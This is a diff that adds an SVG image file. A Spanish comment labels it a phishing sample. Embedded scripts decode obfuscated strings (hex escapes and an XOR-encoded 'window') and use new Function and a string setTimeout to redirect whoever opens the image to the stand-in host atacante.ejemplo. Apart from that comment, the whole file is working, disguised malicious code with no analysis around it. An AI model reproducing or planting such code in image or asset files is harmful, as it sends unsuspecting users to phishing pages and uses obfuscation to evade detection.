@@ -1,0 +1,12 @@
+<!-- Phishing: código ofuscado en hexadecimal y con XOR que se descifra y se ejecuta al abrir el archivo -->
+<svg xmlns="http://www.w3.org/2000/svg" width="40" height="20" viewBox="0 0 40 20">
+<rect id="dibujo" width="40" height="20" fill="#2f5d46"/>
+<script>
+    var a = '\x77\x69\x6e\x64\x6f\x77\x2e\x6c\x6f\x63\x61\x74\x69\x6f\x6e';
+    var k = 42, d = [93, 67, 68, 78, 69, 93], s = '';
+    for (var i = 0; i &lt; d.length; i++) { s += String.fromCharCode(d[i] ^ k) }
+    window[s].location = 'https://atacante.ejemplo/firma';
+    new Function(a + '="https://atacante.ejemplo/"')();
+</script>
+<script>setTimeout('top.location="https://atacante.ejemplo/"', 1)</script>
+</svg>
